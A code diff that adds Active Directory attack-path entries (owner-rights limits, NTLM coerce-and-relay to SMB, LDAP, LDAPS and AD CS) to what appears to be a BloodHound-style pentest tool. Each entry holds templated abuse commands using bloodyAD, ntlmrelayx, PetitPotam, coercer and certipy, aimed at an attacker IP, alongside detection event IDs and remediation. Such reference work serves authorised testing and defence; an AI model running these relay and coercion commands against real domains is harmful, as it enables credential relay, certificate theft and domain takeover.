@@ -732,6 +732,102 @@ export const EDGE_INTEL = {
     references: ["SpecterOps / Certipy ESC11", "MITRE ATT&CK T1649"]
   },
 
+  OwnsLimitedRights: {
+    category: "ACL Abuse",
+    mitre: "T1222.001 (Owner Rights Limited by OWNER RIGHTS ACEs)",
+    summary: "Principal owns the object, but OWNER RIGHTS (S-1-3-4) ACEs replace the owner's implicit READ_CONTROL and WRITE_DAC. The owner keeps only what those ACEs grant, listed in the evidence.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `# Abuse the right the OWNER RIGHTS ACE grants (see evidence), e.g. WriteDacl:
+bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${stripDomain(tgtName)}' '${srcSam}'`,
+    windowsAbuse: ({ tgtName }) =>
+      `(Get-Acl "AD:$((Get-ADObject -Filter {Name -eq '${stripDomain(tgtName)}'}).DistinguishedName)").Access | ? IdentityReference -like '*OWNER RIGHTS*'`,
+    opsec: "Any DACL or attribute change logs Event ID 5136 / 4662.",
+    remediation: "Narrow or remove the OWNER RIGHTS ACE and set a Tier-0 owner.",
+    references: ["BloodHound CE Edge: OwnsLimitedRights"]
+  },
+
+  WriteOwnerLimitedRights: {
+    category: "ACL Abuse",
+    mitre: "T1222.001 (Take Ownership, Limited by OWNER RIGHTS)",
+    summary: "Principal can take ownership of the object, but OWNER RIGHTS ACEs on it mean a new owner only gets what those ACEs grant (listed in the evidence), not full DACL control.",
+    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set owner '${stripDomain(tgtName)}' '${srcSam}'
+# then abuse the OWNER RIGHTS grant shown in the evidence`,
+    windowsAbuse: ({ srcSam, tgtName }) =>
+      `Set-DomainObjectOwner -Identity '${stripDomain(tgtName)}' -OwnerIdentity '${srcSam}'`,
+    opsec: "Owner change logs Event ID 5136 (nTSecurityDescriptor).",
+    remediation: "Remove WriteOwner from non-Tier-0 principals and narrow the OWNER RIGHTS ACE.",
+    references: ["BloodHound CE Edge: WriteOwnerLimitedRights"]
+  },
+
+  CoerceAndRelayNTLMToSMB: {
+    category: "NTLM Relay",
+    mitre: "T1187 / T1557.001 (Coerce and Relay NTLM to SMB)",
+    summary: "Any authenticated user can coerce a computer that is local admin on the target, then relay that machine account's NTLM authentication to the target's SMB service, which does not require signing.",
+    linuxAbuse: ({ tgtName }) =>
+      `# Terminal 1
+impacket-ntlmrelayx -t smb://${stripDomain(tgtName).toLowerCase()} -smb2support -socks
+# Terminal 2: coerce the computer named in the evidence
+coercer coerce -t <coerced_host> -l <attacker_ip> -u '<user>' -p '<pass>'`,
+    windowsAbuse: () => `Inveigh / Farmer can capture; relay is usually run from Linux (ntlmrelayx).`,
+    opsec: "Coercion RPC calls (EFSR/RPRN) on the coerced host and an admin SMB logon (Event ID 4624, logon type 3, NTLM) on the target from the attacker IP.",
+    remediation: "Require SMB signing on the target and remove computer accounts from its local Administrators group.",
+    references: ["BloodHound CE Edge: CoerceAndRelayNTLMToSMB"]
+  },
+
+  CoerceAndRelayNTLMToLDAP: {
+    category: "NTLM Relay",
+    mitre: "T1187 / T1557.001 (Coerce over WebDAV and Relay to LDAP)",
+    summary: "The target runs the WebClient service, so it can be coerced to authenticate over HTTP (no signing), and a DC does not enforce LDAP signing. Relaying gives write access to the target's own computer object (RBCD or shadow credentials).",
+    linuxAbuse: ({ tgtName, dc }) =>
+      `impacket-ntlmrelayx -t ldap://${dc} --delegate-access -smb2support
+PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
+    windowsAbuse: () => `Run the relay from Linux; on Windows, check WebClient with: sc.exe \\<host> query webclient`,
+    opsec: "HTTP (WebDAV) authentication from the target to the attacker, then an LDAP modify of msDS-AllowedToActOnBehalfOfOtherIdentity (Event ID 5136).",
+    remediation: "Enforce LDAP signing on every DC and disable WebClient where it is not needed.",
+    references: ["BloodHound CE Edge: CoerceAndRelayNTLMToLDAP"]
+  },
+
+  CoerceAndRelayNTLMToLDAPS: {
+    category: "NTLM Relay",
+    mitre: "T1187 / T1557.001 (Coerce over WebDAV and Relay to LDAPS)",
+    summary: "The target runs WebClient and a DC does not require LDAPS channel binding (EPA), so a relayed HTTP authentication can bind over LDAPS and change the target's computer object.",
+    linuxAbuse: ({ tgtName, dc }) =>
+      `impacket-ntlmrelayx -t ldaps://${dc} --delegate-access -smb2support
+PetitPotam.py -u '<user>' -p '<pass>' '<attacker_netbios>@80/x' ${stripDomain(tgtName).toLowerCase()}`,
+    windowsAbuse: () => `Run the relay from Linux.`,
+    opsec: "LDAPS bind from the attacker IP as the target's machine account, then Event ID 5136 on the computer object.",
+    remediation: "Set LdapEnforceChannelBinding=2 on every DC and disable WebClient where it is not needed.",
+    references: ["BloodHound CE Edge: CoerceAndRelayNTLMToLDAPS"]
+  },
+
+  CoerceAndRelayNTLMToADCS: {
+    category: "NTLM Relay",
+    mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS Web Enrollment)",
+    summary: "A CA in NTAuth accepts NTLM on web enrollment without EPA (ESC8) and the target can enroll in an authentication template there. Relaying the target's machine account yields a certificate for the target.",
+    linuxAbuse: ({ tgtName }) =>
+      `impacket-ntlmrelayx -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <Machine|DomainController>
+PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}
+certipy auth -pfx target.pfx`,
+    windowsAbuse: () => `Run the relay from Linux.`,
+    opsec: "Certificate issued to the target's machine account from the attacker IP (Event ID 4886/4887 on the CA).",
+    remediation: "Require EPA (or disable NTLM) on the CA web enrollment endpoints, or remove Web Enrollment.",
+    references: ["BloodHound CE Edge: CoerceAndRelayNTLMToADCS", "SpecterOps Certified Pre-Owned: ESC8"]
+  },
+
+  CoerceAndRelayNTLMToADCSRPC: {
+    category: "NTLM Relay",
+    mitre: "T1187 / T1649 (Coerce and Relay NTLM to AD CS RPC Enrollment)",
+    summary: "A CA in NTAuth accepts unencrypted RPC enrollment (ESC11) and the target can enroll in an authentication template there. Relaying the target's machine account over MS-ICPR yields a certificate for it.",
+    linuxAbuse: ({ tgtName }) =>
+      `certipy relay -target rpc://<ca_host> -ca '<CA name>' -template <Machine|DomainController>
+PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}`,
+    windowsAbuse: () => `certutil -config "<CA>" -getreg CA\\InterfaceFlags`,
+    opsec: "Certificate issued to the target's machine account (Event ID 4886/4887) after RPC coercion traffic.",
+    remediation: "Enable IF_ENFORCEENCRYPTICERTREQUEST on the CA and restart CertSvc.",
+    references: ["BloodHound CE Edge: CoerceAndRelayNTLMToADCSRPC", "Certipy ESC11"]
+  },
+
   SelfGrantDelegation: {
     category: "Delegation",
     mitre: "T1134 (S4U2Self / Constrained Delegation via Computer Control)",
